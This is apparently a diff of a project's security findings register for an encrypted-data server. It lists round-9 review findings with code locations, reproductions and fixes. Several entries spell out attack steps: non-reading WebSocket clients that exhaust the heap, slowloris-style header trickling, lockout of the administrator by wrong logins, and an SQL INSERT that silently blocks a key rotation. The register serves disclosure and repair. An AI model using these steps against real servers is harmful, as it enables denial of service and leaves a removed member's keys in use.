-- Relevance: Accept: accepted for 2.0 by the owner, 2.1 candidate. The guess rate is bounded by the cost of the passphrase work (the places) and the passphrase floor is an estimated 64 bits; no data loss; a flood is a temporary denial of service, as before.
-- Where: LoginDelay (`failed` records and returns the wait, `await` sleeps outside the lock), AbstractManager (`settleDelay` after the place is closed), MasterKeyManager.perform, PassphraseLimit
-- Reproduction: Parallel wrong logins for one name from one source: the delay (100 ms doubling to 5 s after three free wrong answers of a name and source) slows a guesser which waits for each answer to one guess per 5 s, but a guesser which sends many requests at once is held only by the places: 5 guesses a second per source on 8 cores or fewer, 10 on 16; 5, 10, 20 and 40 a second stone-wide on 2, 4, 8 and 16 cores (a place is about a fifth of a processor-second, the share of one source 25 %); beyond that a request waits at most 2 s and gets 503.
-- Residuals, named by the reviews of 00b80d9b:
-  - A sustained parallel flood of wrong logins from a shared address (one source behind an untrusted proxy, one NAT) still fills that source's share of the places, and the owner's login from the same source then gets 503 (SERVICE_BUSY), checked or not: the `HTTP4-2` shape, which stays open.
-  - `accepted()` ends the delay of the name and source: on a shared source (a proxy, a NAT) a guesser's delay ends when the owner logs in with the right passphrase.
-  - The sleepers are held on the worker pool: at most 16 per source and 64 in all, platform threads (Quarkus workers: the larger of 200 and 8 per core, so 200 on 2 cores; a sleeper which finds the waiting full is answered at once, still counted). A source parks at most 16 of the 200 workers, all sources at most 64; the other requests find workers. The same number as before the change.
-  - A sleeper of the MasterKey path, or of a row which fails its seal, holds a database connection for reads it has already done (the normal login holds none: `findAccount` and `begin` commit first); the sleep of the claim path of a stone without accounts was removed (a refusal there is not counted).
-  - A weak operator-set `EDS_CLAIM_CODE` (at least 16 characters, length only) is guessable at the places' rate until the stone is claimed (20 bits in under a day, 30 to 35 bits in a few years); the generated 128-bit code is out of reach. `R6-BBOX-14` stays Accepted.
-  - A prober can tell "no accounts yet" from "has accounts" after the free failures: the delay applies to a wrong request on a claimed stone and never on a stone without accounts. No other answer of the stone tells it before the claim, and no name is told.
-- To close it (2.1 candidate): the trusted-proxy mechanism (option C of `.claude/scratch/work/base2-design.md`: a socket file only the proxy may open, or a secret header), so proxied clients are separate sources and the owner's source is not the guesser's; and a better brake of the guess rate than the cost of the places (a cap of the guesses of one name which are under way at once, or a per-name budget). See also `HTTP4-2` and `AUTH-2`.
-- Fix of the cause (done): 00b80d9b; the guard tests are in AuthenticationDelayTest, LoginDelayTest, ClaimCodeTest and the MasterKey tests (four were red before the change).
+#### R9-HTTP-4 / R8-HTTP-2a: An anonymous client takes the stone down through the socket: a connection the hub closes is not closed on the wire while the client does not read, and its queued pongs stay (R8-HTTP-2a is not bounded by the 5 seconds)
 
-### AVAIL-4 / R6-HTTP-9 / R8-HTTP-8: No read/idle timeout and no connection cap: slow-request (slowloris) connections stay open indefinitely
+- Severity: High; run by the reviewer
+- Scope: The stone; relevance: Fix first (proposal)
+- Where: SocketHub.java :1308-1318 (`drop`: `stopWaiting`, then the ERROR frame through the blocking sender, `closeAfterSends`, `closeNow` after the close timeout), :1329-1342 (`refuse`), :1531-1546; SocketEndpoint.SessionConnection.close; quarkus-http-websocket 5.5.0 (`UndertowSession.closeInternal`, `FrameHandler.onPingFrame`); SECURITY.md (the accepted limit R8-HTTP-2a)
+- What: `session.close()` queues a Close frame and closes the channel only when that frame is written. For a client which does not read, with data in the outbound buffer already, it is never written and the TCP connection stays; the library answers every ping with a queued pong until the session is marked closed, which the hub does 10 s after the 5 s of the AUTH, and by then it has given the pre-AUTH place back and forgotten the client. The attacker opens the next connection while the pongs of the one before stay in the heap, and a byte now and then on each keeps the idle timeout away. SECURITY.md accepts the growth by pongs as bounded "before AUTH by the 5 seconds"; it is not bounded at all, from one source and inside the limit of 8 waiting sockets per source. The same holds for an authenticated connection closed for "Too much is waiting".
+- Reproduction: Run by the reviewer on a stone-only JAR built from a copy of the tree, a test stone with `-Xmx512m`, loopback: eleven staggered connections (at most three before AUTH at once) which upgrade, never read and send pings; after about 330 MB in 25 s `POST /api/v1/version` timed out from then on and the log shows OutOfMemoryError on acceptor and worker threads; all eleven connections were alive at 75 s. One connection: 68 MB of pings accepted over 14 s without AUTH. Over a network the pace is the attacker's bandwidth.
+- To close it: Close the transport, not the session: `forceClose()` (or the Netty channel) at once for `refuse` and for the AUTH timeout, and after the close timeout otherwise; no blocking ERROR frame for a peer which does not read; stop reading (or close) when the channel is not writable before AUTH. Then correct the sentence of SECURITY.md. A test with a client which never reads.
 
-- Severity: Low; CONFIRMED
-- Status: Partly (703ce1c1, 996f91e0); rest: BLACKBOX4-9. this file on 2026-12-01: fixed with gaps (no connection cap, no header-read timeout); round-2 held as documented with gaps; round-3 HTTP3-1 slow bodies fixed 996f91e0 (held round 4); round-4 BLACKBOX4-9: a trickled header keeps a connection for ever
-- Scope: Backend
-- Relevance: Accept: left: a trickled header keeps a connection (BLACKBOX4-9); needs a sustained outside attacker, temporary, no header deadline in Vert.x
-- Where: eds-quarkus/src/main/resources/application.properties (idle/read timeouts; no connection cap, no header deadline)
-- Reproduction: Open connections and send an incomplete request head a byte at a time; a head trickled a byte every 50 s was still open after 152 s.
-- To close it: A header-read deadline (not possible with current Vert.x) or make the proxy templates' header timeouts and a per-address connection cap a documented requirement
-- Owner decision: header read deadline not possible with current Vert.x (mitigated in proxy templates): accept?
-- Re-found in round 6 (R6-HTTP-9): no connection cap; the reviewer adds that a comment in application.properties :89-97 calls an earlier stall of the HTTP layer's connection limit "not understood" (a leaked counter is speculation, nothing found to check)
-- Re-found in round 8 (R8-HTTP-8; PoC): 4000 connections with half a request line sent were accepted from one address (4046 descriptors in the stone; a POST was answered in 10 ms meanwhile). New facet: the container image sets no `--ulimit nofile`, so a default of 1024 is reached by one source (with the WebSockets of R5-HTTP-11 too). Fix named: document `ulimit -n` or `--ulimit nofile` in the `stone` script, or a per-source connection cap in the proxy.
+#### R9-DATA-1: A sealed time which falls in the hour the clock of the JVM skips in spring is stored an hour later than it was sealed: the Circle or Member row then fails its own seal
 
-### AUTH-2: With the lock enabled, anyone can lock out any account, including the System Administrator
+- Severity: Medium; traced by the reviewer
+- Scope: The stone; relevance: Fix first (proposal)
+- Where: CircleEntity.java:165-181 (`rotate_circle_key_due`), MemberEntity.java:439-466 (`invitation_expire`); Utilities.newDate (UTC wall clock as LocalDateTime); accessories/podman/Containerfile:34 and eds.sh:987 (`TZ=Europe/Berlin`), stone:1574 (the time zone of the host); no `hibernate.jdbc.time_zone` and no `user.timezone` anywhere
+- What: The seal is made over the `LocalDateTime` of the entity; Hibernate binds it as `Timestamp.valueOf(...)` in the time zone of the JVM. A value which reads 02:00 to 02:59 on the last Sunday of March does not exist in a zone with summer time and is stored as 03:xx, so the stored value is not the sealed one and every later load fails `RowSealListener.check`. Without any attacker: a Trustee removed or leaving, a rotation asked for, a Circle made or an invitation issued so that the time written is in that hour (UTC read as local). The Circle answers INTEGRITY_ERROR to all its Trustees (and at their logins), a false tamper alarm is counted, and the rotation which the removal asked for cannot run, until the operator starts once with `EDS_RESEAL_ON_START`. The unsealed times (session expiry, `added`) shift by an hour in the same window.
+- Reproduction: The reviewer bound `2027-03-28T02:30` on H2 2.4.240 with `-Duser.timezone=Europe/Berlin`: stored and read back as 03:30; with UTC it is kept. The whole way through a seal was not run.
+- To close it: `hibernate.jdbc.time_zone=UTC` for both persistence units (or the direct java.time binding), and the JVM in UTC (`-Duser.timezone=UTC`; no `TZ` in the image). A test which seals and reloads a time of the skipped hour in a zone with summer time.
 
-- Severity: Medium; CONFIRMED
-- Status: Accepted (owner, 2026-12-07): the lock stays off by default and the trade-off is written down. Before: Open (parked fix). code: CommonDao.beginAttempt counts failures by memberId only (no source); the default-delay variant R2-AUTHZ-1 was fixed by 55baa707 (held round 3), but round-4 authz lists AUTH-2 as known open
-- Scope: Backend
-- Relevance: Owner decision: question: hard lock per account, per (account, source), or never for the Stone Administrator? Now: the lock is off by default (eds.auth.max.failed.attempts 0); when an administrator enables it, failures count per account and anyone can lock any account for 15 minutes
-- Where: eds-core/.../model/CommonDao.java:beginAttempt, managers/AuthAttempts.java
-- Reproduction: With eds.auth.max.failed.attempts=3, three wrong logins for the administrator's name make the right passphrase fail for 15 minutes; name variants share the counter.
-- To close it: Lock per (account, source) or never hard-lock the Stone Administrator, and let an administrator end a lock
-- Owner decision: per-source brute-force lock (many sources get more guesses; NAT neighbours lock together); the login delay itself never refuses since 00b80d9b
-- Fix reviewed on iteration/round-2: 03e009c1 (failed logins locked per source, after F3 review F3-2 found the same flaw; not reviewed again; combined tree RED)
+#### R9-CRYPTO-1: `eds_keys` is not sealed and decides whether a rotation which is due starts: one row written by a database writer keeps a removed Trustee's Circle Secret in use, with no seal failing and nothing counted
 
-### AUTH-6 / R6-AUTHZ-2 / R8-AUTHZ-1: A pending invitation outlives the rights of the one who issued it
+- Severity: Medium; read in the code again by the coordinator
+- Scope: The stone; relevance: Owner decision
+- Where: RotationManager.begin :132-153; RotationDao.findKey; KeyEntity (no seal; eds-schema.sql :344-355); RotationBean.rotateOnce (a null rotation ends without a line); SECURITY.md :538
+- What: `begin()` answers "nothing to do" when the newest ACTIVE row of `eds_keys` is not the key the Trustee's request unwrapped, or when a RETIRING row exists which is not the handoff's previous key. A database writer inserts one row (`status` ACTIVE or RETIRING) and the rotation which the sealed due date demands never starts; the claim is granted each time, so `ClaimWatch` reports nothing overdue. New content stays under the secret the removed Trustee knows. SECURITY.md says "Someone with the database cannot null the date a removed Trustee's Circle Secret is due to be rotated"; the date is sealed, its effect is not. The end state is that of the accepted replay of an old row (R5-CRYPTO-1) and of the held claim (PEER-2), but this way needs no old copy and is invisible.
+- Reproduction: Not run. Remove a Trustee, `INSERT INTO eds_keys(circle_id, algorithm, status) VALUES (<circle>, 'AES_GCM_256', 'RETIRING')`, use the Circle: no rotation, no alarm.
+- To close it: Seal `eds_keys` (id, Circle, algorithm, status), or at least raise the row alarm and an ERROR when a Circle whose rotation is due has key rows which disagree with the sealed Trustee rows; else write it into SECURITY.md, "What a database writer can still do", and correct the sentence of :538.
 
-- Severity: Medium; CONFIRMED
-- Status: Accepted (small groups: hostile demoted Circle Administrator needed; invitations expire). code: the grant has no inviter at feature/refactor and the acceptance does not look at the inviter (invited_by exists only on iteration/round-2, for quotas); not re-reported later
-- Scope: Backend
-- Relevance: Accept: needs a hostile, demoted Circle Administrator; a pending invitation expires (168 h)
-- Where: ProcessMemberManager.inviteMember / processInvitation, InvitationEntity
-- Reproduction: B (Circle ADMIN) invites newbie with trustLevel ADMIN, A demotes B to READ, then the token is accepted: newbie becomes ADMIN of the Circle.
-- To close it: Store the inviter on the grant, require it to be ADMIN at acceptance and cap the level; drop grants on demotion or removal; list and revoke pending invitations
-- Note (ACCESS-1, owner 2026-12-07): an administrator who is not the Stone Administrator cannot delete the users they invited, so cannot withdraw a mistyped invitation; accepted and documented
-- Re-found in round 6 (R6-AUTHZ-2): the same flaw (`processInvitation :1064-1090` checks only token, expiry and key status; no inviter column); new: the rotation start re-wraps for the Trustee which the old invitation made, so it is permanent, and the delete or invalidation of the inviter does not end it either. The reviewer rated it Medium; the row keeps its rating (a hostile, demoted Circle Administrator is needed, expiry 168 h)
-- Re-found in round 8 (R8-AUTHZ-1; reviewer: Medium; PoCs `authz/t3.py`, `t4.py`, `t5.py`, `t15.py`): the same flaw. PoC of the demotion: alice makes dave ADMIN of a Circle, dave invites eve at ADMIN, alice demotes dave to READ, eve accepts and is an ADMIN Trustee (a demotion rotates nothing, so the grant lives until the invitation expires, 168 h by default, up to 30 days). New: (a) a removal defeats the grant only once a Trustee's request has completed the rotation (`RotationManager.start` drops the grants, R5-AUTHZ-4): 18 s after the removal, with no Trustee request in between, the invitation was still accepted and the account was an ADMIN Trustee with the current Circle Secret; after the rotation the acceptance gives an account with no Circle. So after a removal the window is 'while nobody uses the Circle'; a demotion is never defeated. (b) A Circle Administrator can neither see nor revoke the pending invitations of the Circle (inviting the same name again is refused as pending, `deleteMember` is the Stone Administrator's); the only way to end one is a rotation of the Circle Secret. The inviter column on the grant is a schema change: if the owner reopens the row it is decided before go-live; a variant without schema: drop every pending grant of the Circle in `removeTrustee` and when a trust level drops below ADMIN. The status stays Accepted.
+#### R9-HTTP-1: `EDS_INSECURE_REQUESTS=disabled` closes the plain port only when it is given as a system property or in the environment
 
-### AUTH-8: Dummy PBKDF2 for an unknown name uses the current iteration setting, not the account's: timing oracle for names after a change of eds.crypto.pbe.iterations
+- Severity: Medium; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-quarkus PlainHttpSelection.java :58-62 (`System.getProperty`, `System.getenv` only); TransportPolicy; SECURITY.md :461, RUNNING.md (the table of the properties)
+- What: The config source which tells the HTTP layer `disabled` reads the system property and the process environment only. A stone which gets the value from another Quarkus config source (a `.env` file beside the JAR, `application.properties` in `config/`) keeps the plain port open, while the transport policy, which reads the configuration, takes `disabled` as "no redirect": plain HTTP is then answered as it is. The container (an env file of Podman) is not affected.
+- Reproduction: Not run (read in PlainHttpSelection by the coordinator, in TransportPolicy by the reviewer).
+- To close it: Read the choice through the configuration in both places, or refuse to start when the two disagree.
 
-- Severity: Medium; CONFIRMED
-- Status: Partly (b4007a18); rest: see details. code: the dummy takes the costliest account's cost, but accounts are not re-derived with the current iterations at login, so older cheaper accounts still answer faster than unknown names; not re-attacked later
-- Scope: Backend
-- Relevance: Accept: left: accounts are not re-derived with a raised iteration count, so after a change of eds.crypto.pbe.iterations an outsider can tell names by timing; names only, no content
+#### R9-HTTP-5: Nothing bounds the authenticated socket connections of one Member or what they hold unsent together: one Member can fill the heap
+
+- Severity: Medium; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketHub.java :134 (`MAX_PENDING_SENT`, 32 Mi characters a connection), :179 (`clients`: no cap per Member, Session or stone), :1497-1504
+- What: A Member with READ in one Circle opens N connections, joins, asks with LIST and GET until each backlog is just under its limit and never reads: N times 32 to 64 MB of heap, so 20 to 40 connections fill 1 to 2 GB. `application.properties` says connections are unbounded by design ("the proxy bounds them"), but a limit by address in the proxy does not bound this memory. The open part of R5-HTTP-11 (no limit of connections per Member after AUTH), with its cost.
+- Reproduction: Not run.
+- To close it: A cap of connections per Member or Session (8 to 16) and one budget of the stone for the characters waiting to be sent, as `BodyGate` has for request bodies.
+
+#### R9-AUTHZ-2: Status keys are made and withdrawn by any account with the role ADMIN, with a Session; the documents say the Stone Administrator
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Owner decision
+- Where: StatusManager.administrator :120-124 (`getMemberRole() != ADMIN`), createKey :160, deleteKey :169; STATUS.md; SECURITY.md (changes of the stone are checked against the sealed mark)
+- What: An administrator by role who is not the Stone Administrator, or a stolen Session of one, makes a status key: a credential which does not expire, belongs to nobody and keeps reading the status after that account is demoted or deleted; the same account withdraws the keys of the Stone Administrator.
+- Reproduction: Not run.
+- To close it: `requireStoneAdministrator()` in createKey and deleteKey (the read stays with the role), or write the exception into STATUS.md and SECURITY.md.
+
+#### R9-AUTHZ-3: The login delay overflows and switches itself off when `eds.auth.delay.base.millis` is 8590 or more
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: LoginDelay.java :95-96 (`MAX_DOUBLINGS = 30`, "2^30 times the longest base is still a long"), :214-217; Settings.MAX_AUTH_DELAY_MILLIS = 60000
+- What: `toNanos(baseMillis) << min(doublings, 30)` is larger than a long from a base of 8590 ms (the setting allows up to 60000). The negative result goes through `Math.min(capNanos, ...)` and puts the next free moment in the past: after the free attempts and about 30 counted wrong passphrases of one name and source, every further wrong answer comes without a delay (with a base of 60000 from the 28th doubling).
+- Reproduction: Arithmetic only: 8589 ms stays positive at 30 doublings, 8590 does not.
+- To close it: Clamp before the shift (the cap when `doublings >= Long.numberOfLeadingZeros(baseNanos) - 1`); a test at the largest base.
+
+#### R9-AUTHZ-4: An invalidated account can be made a Trustee again, which defeats the rule of the last Trustee
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: ProcessMemberManager.invalidate :998-1030, addToCircle :505-524; ProcessTrusteeManager.addTrustee :117-119
+- What: `invalidate()` takes the account out of its Circles so that it never counts as "another Trustee", but nothing marks the account. A Circle Administrator adds it as ADMIN and leaves: the Circle is left with one Trustee whose keys nobody holds; its data is unreadable and counts against the ceiling until the Stone Administrator deletes the Circle.
+- Reproduction: Not run.
+- To close it: A sealed mark set by `invalidate()` and refused wherever a pending invitation is refused (a schema change: decide before go-live).
+
+#### R9-AUTHZ-5: Two inviters who replace the same expired invitation at the same moment leave one which cannot be accepted
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: ProcessMemberManager.inviteLocked :299-302, :419-447; acceptance :1275-1292
+- What: The expired row is read and written again without a lock and inviters of different Circles share none: the second token wins, the row carries the grants of both Circles, and the acceptance fails on the first grant until the expiry or a rotation.
+- Reproduction: Not run; a narrow window.
+- To close it: `lockMemberIfThere` on the expired row and a read anew before it is replaced, or skip and delete a grant which does not open at the acceptance.
+
+#### R9-CRYPTO-2: A rotation of a Circle Secret which ends with an exception is offered again at every request of a Trustee, with no wait
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: RotationBean.rotate :133-149 (catch RuntimeException, ERROR with the stack, `finished`); `CircleRotations.retryLater` is called for the outcome MORE only (:166)
+- What: A lasting failure in `RotationManager.start` (a Trustee row which fails its seal, a damaged `external_key` or `circle_key`, neither of which a seal covers) makes every request of the Circle claim the advisory lock (up to 20 s on the request thread), start a job, lock the Circle row and write an ERROR with a stack trace; the rotation never starts and the old secret stays in use. A database writer causes it with one UPDATE. Visible only as the flood of ERROR lines (the held claim of PEER-2 is at least counted). Extends REV-N3.
+- Reproduction: Not run.
+- To close it: `retryLater` (or a shorter wait) in the RuntimeException branch, and the Circle in the status as an overdue claim is.
+
+#### R9-CRYPTO-3: The start sets up a first MasterKey on a database which is not empty, and commits it
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyManager.loadAtStartup :158-165 (`stored == null` -> `setupMasterKey`), :853-870; ManagementBean.loadMasterKey :316-342
+- What: When the `eds_masterkey` rows are gone (a partial restore, a database writer) and the stone starts with its usual source, it makes a new version 1 with a new salt and writes the seal manifest anew, without looking whether the stone has accounts or Circles (the request path refuses that, `claimStone`). The settings then fail their seals and the stone stays locked, but nothing rolls back: the new row and manifest are committed, the old row can no longer simply be put back, and the operator is pushed to `EDS_RESEAL_ON_START`, which blesses every row as it stands.
+- Reproduction: Not run.
+- To close it: In `loadAtStartup`, with no MasterKey row and `countMembers() != 0` or `countCircles() != 0`: stay locked with an ERROR and change nothing; mark the transaction for rollback whenever the start ends locked.
+
+#### R9-CRYPTO-4: In a MasterKey replacement the wait before rows are sealed with the new version (30 s) is shorter than the watch of the other stones (60 s): a stone which missed the message raises false integrity alarms
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyRotationBean.java :50 (`GRACE_MILLIS = MasterKey.DEFAULT_NEWER_DELAY_MILLIS`, 30000), :56 (`RETIRE_GRACE_MILLIS` 90000); MasterKeyRotationRunner.java :79 (`every = "1m"`); RowSeal.verify, MasterKey.lacksNewer
+- What: A stone which did not get the peers message loads the new version at its next minute tick only. Until then (up to about 30 s) every row the job has sealed anew fails on it: INTEGRITY_ERROR or a wrong passphrase, the row alarm, the counter. It heals at the tick; it is a false tamper alarm in the one procedure in which the operator is told to watch for them.
+- Reproduction: Not run; needs a lost or late notification.
+- To close it: A first wait longer than the watch (90 s, as the retire wait), or let the job see that the other stones have the version.
+
+#### R9-CRYPTO-5: A long transaction can write back values sealed with a MasterKey version which was retired meanwhile
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MasterKeyRotationManager.rewrapUnchecked :297-325, retire :430-447; MemberEntity, TrusteeEntity, InvitationEntity (no `@Version`, no `@DynamicUpdate`)
+- What: A request which loaded an entity before the job reached it and flushes it after `retire` writes all columns of its stale copy, the old-version salt, private key or Circle Secret among them, under a new row seal; they can then never be opened. It needs a transaction which lasts over the retire (90 s and more) and dirties a Member or Trustee row late; no such request was found. The same family as NEW-7.
+- Reproduction: Not run.
+- To close it: `@DynamicUpdate` or a version column on the entities which hold MasterKey-sealed values, or let `retire` take the row locks first.
+
+#### R9-CRYPTO-7: A MasterKey request can unlock a stone on an older version although the newest row is marked retired; the start refuses that
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: MasterKeyManager.java :196-202 (the start), :693-713 (the request); SECURITY.md :451, :453
+- What: "A stone which starts while the newest row is marked retired stays locked" holds for the start only. It needs the credential of the Stone Administrator and a database writer.
+- Reproduction: Not run.
+- To close it: The same check on the request path, or the sentence in SECURITY.md.
+
+#### R9-FEAT-1: The storage ceiling counts the parts of content only: any account fills the database around it with Circles, empty Data Objects and Trustee secrets
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Owner decision
+- Where: StorageCeiling.java; CommonDao.java :753-836 (`eds_data_parts` only); ProcessCircleManager.createCircle :118-203 (every Member, no count); ProcessTrusteeManager :198-263; ProcessDataManager :136-162
+- What: A standard account which repeats `createCircle` with a 32 KiB `circleKey` and a 64 KiB secret stores about 100 KiB a request outside `eds.data.max.total.size`; a WRITE Member does the same with empty Data Objects and folders, a Trustee with their own secret. Only the write places slow it; the ceiling reports room while the disk fills (see R6-BBOX-11, R8-FEAT-12). Not among the accepted limits of SECURITY.md.
+- Reproduction: Not run.
+- To close it: A limit of Circles per Member and per stone and of Data Objects per Circle, or count the sealed `circleKey` and secret bytes against the ceiling.
+
+#### R9-FEAT-2: The protection of a feature folder hangs on the unsealed `name` of its row
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Accept (proposal)
+- Where: FeatureFolder.isFeatureFolder :61-67, isSwitchedOff :95; MetadataEntity.sealFields (the name is not in it); `circle_feature_folder_fk ON DELETE CASCADE`
+- What: Both tests ask `name.startsWith(".")` before they look at the sealed `eds_circle_features.folder_id`. A database writer renames the folder (the seal holds): a WRITE Member then adds, moves and renames Data Objects in it, deletes it when empty (the cascade removes the feature of the Circle, an act of an administrator), and the folder of a feature which is OFF can be listed. Extends REV4-1, which accepts unsealed names as "a Member sees the wrong name" only.
+- Reproduction: Not run.
+- To close it: Decide by `findCircleFeatureByFolder` for every folder under the root, or seal the name of a feature folder.
+
+#### R9-FEAT-3: `keep: age` does not count on the read paths of the Data API: an expired entry stays readable there (the part of R5-FEAT-3 which was not closed)
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: FetchDataManager.java :148, DownloadDataManager.java :155, MediaManager.downloadToken :109 (each asks `FeatureFolder.isSwitchedOff` only)
+- What: The feature API hides an entry past its age (`FeatureManager.expiry`, `FeatureDao.notExpired`), and FEATURES.md says it is shown "in no state of the feature". A READ Trustee who lists the root with `includeHidden` and the `.location` folder reads `track` entries older than the declared 24 hours through `/data`; they are deleted at the next add or listing of a feature which is ON, and never while it is READONLY. The row R5-FEAT-3 left the file on 2026-12-07 with this part open.
+- Reproduction: Not run.
+- To close it: In `FeatureFolder`, an entry past the age of its kind is "not found", as a switched-off feature is.
+
+#### R9-FEAT-4: Two small faults of the entry code: a replacement under `keep: member` keeps the old `about`, and a feature removed and switched on again while a write waits ends as an internal error
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: FeatureManager.java :416-424, :925-947 (`replace` never sets `aboutId`); :732-739 (`stillWritable` refreshes a row which may be gone; `pruneExpired` :1063-1066 compares the ids)
+- What: (a) A kind declared `keep: member` with `about`: a Member who writes about A and then about B keeps one entry with the new content which still says A, is removed with A, and whose closed check ran against B (no declaration which is shipped combines the two; see R8-FEAT-5). (b) `EntityNotFoundException` is not an EDSException, so the request ends as an unexpected failure in place of a 404; nothing is written.
+- Reproduction: Not run.
+- To close it: (a) set `aboutId` in `replace`, or refuse `member` with `about` in a declaration; (b) compare the id of the row found with the one read before.
+
+#### R9-HTTP-2: `eds.stream.max.downloads` and `eds.stream.max.uploads` are not held below the pool of connections, though the code and SECURITY.md say so
+
+- Severity: Low; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: SettingManager.java :371-373 (0 to 1000, 0 = no limit); StreamLimit (class comment); WriteLimit.take; SECURITY.md, "Places of the streams"
+- What: With the limit set to 30 or to 0 by the Stone Administrator, five Members with six streams each make `running()` reach the budget (24 at a pool of 30): every write of the stone is answered 503 while the streams are held, and each stream holds a connection, so logins and reads starve too. "They hold at most 16 of the 30 connections" is true at the default only.
+- Reproduction: Not run.
+- To close it: Refuse a value above the budget of the pool less a reserve (and 0) in `SettingManager`, or clamp it in `Settings`.
+
+#### R9-DATA-2: The peers channel: a deaf LISTEN connection is never noticed, a body over 2 MiB is sent though every receiver drops it, and a stone which just started takes replayed messages within the clock skew
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Accept (proposal)
+- Where: PostgresPeers.java :211-220; Peers.java :406-428 (`pieces`), :461, :468, :537 (`sent < connectedAt`)
+- What: (a) On a half-open connection `getNotifications` times out for ever; the stone already hears its own `alive` every 5 s on the channel and does not use it as a heartbeat: it takes its peers for gone and misses SETTINGS, MASTERKEY and ACCESS until the socket fails. (b) The sender has no bound: a body over about 2.09 M Base64 characters goes out as hundreds of NOTIFYs which each receiver drops, the hole makes them run `gap()` (every socket client is closed), and the answer to the hello (`PRESENCE_ALL`, unbounded) can be too large again, every 5 s. (c) A new stone has no memory of sequences; a sender whose clock is ahead (up to 120 s is taken) can have its last messages replayed once by whoever can NOTIFY (every handler is checked against the database or cosmetic; `rotation-wait` holds a rotation back for an hour).
+- Reproduction: Not run.
+- To close it: (a) "own alive not heard for longer than the gone time" reconnects; (b) refuse or split at the sender and log; (c) an epoch or nonce of the hello in the answers.
+
+#### R9-TEST-1: Two tests of `WriteLimitTest` fail in the whole run of `eds-core` and pass when the class runs alone
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: The stone; relevance: Fix if cheap
+- Where: eds-core/src/test/java/net/haugr/eds/core/stream/WriteLimitTest.java :402-428 (`testAnEntryLimitsTheWaitForALockAndACommitGivesTheOldLimitBack`: expected 3000 but was 888; `testARollbackLeavesTheWrittenLimitOnTheConnection`: expected 888 but was 2000)
+- What: Seen on 2026-12-10 in `./mvnw -o -pl eds-api,eds-core -am test` at 374ac663 (2551 tests of eds-core, 3 failures, 27 skipped; the third is TEST-2). The two tests read and set the lock timeout of the one connection of the test database and the system property `eds.db.lock.timeout`, which other tests set too: the values they met (888, 2000, 3000) are those of one another and of other classes, so the result hangs on the order and on what ran before. Alone the class passes, 27 of 27. A flaky test is a defect (Definition of done).
+- Reproduction: `./mvnw -o -pl eds-api,eds-core -am test`; then `-Dtest=WriteLimitTest`.
+- To close it: Each test sets and restores the lock timeout of the connection and the system property itself (before and after), or takes a connection of its own.
+
+#### R9-HTTP-6: An ACCESS message which is lost between two stones is never made up for, against SECURITY.md: the socket of a removed Trustee on the other stone keeps getting the entries of the Circle
+
+- Severity: Low; plausible: the logic was traced, the effect not shown
+- Scope: The stone; relevance: Fix if cheap
+- Where: SocketHub.java :590 (`onGone` clears the presence only), :804-808; Peers.java :448-454 (messages dropped for a clock skew over 120 s), :546-549; PostgresPeers.java :108-120, :210-216 (`close()` drops what waits to be sent)
+- What: SECURITY.md says "a stone which misses the message still ends the access at its next check, which reads the database". A check happens only when a version is raised, which only a message does; a miss heals only when a hole in the sender's numbers is seen. None is seen when the sending stone stops with the NOTIFY still queued, when its database connection was down for over 15 s (the others forget it and take any higher number afterwards), or when the clocks differ by more than 120 s (every message is dropped with one WARN a minute). The socket of the Member on the other stone then keeps getting ADDED and CHANGED entries (clear content for a room) and signals until the Session ends or another change touches the Circle or the Member. REST and the socket's own requests are refused; only the push leaks.
+- Reproduction: Not run.
+- To close it: In `onGone` and when messages are dropped for the skew: raise the version of everyone and run `checkAll()`; send what waits at a stop; check joined connections from time to time.
+
+#### R9-AUTHZ-6: Small items of the account code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: ProcessMemberManager.java :143-146, :1010-1014, :1047-1052; AbstractManager.java :413-414
+- What: (a) "Not the passphrase the account was made with" compares the bytes, PBKDF2 sees the NFKC form: a passphrase which differs only in its Unicode form passes and is the same key (found by two reviewers; SECURITY.md :173). (b) INVALIDATE and the delete of the own account only refresh after the lock, where UPDATE, REKEY and RECOVER refuse when the passphrase changed meanwhile. (c) The removal of an expired Session is followed by a throw, so it is always rolled back; the hourly sweep removes the row.
+- Reproduction: Not run.
+- To close it: (a) compare the normalised forms; (b) `lockAndRereadMember` and refuse on false; (c) drop the line or remove in a transaction of its own.
+
+#### R9-CRYPTO-6: Small items of the key code
+
+- Severity: Info; traced by the reviewer
+- Scope: The stone; relevance: Fix if cheap
+- Where: MasterKeyRotationManager.seal :468-491, anewTrustee :527-536; MasterKey.java :554-569, :956-961; DataStreams.java :168, :256-285, :308-322; CircleRotations.offer :129
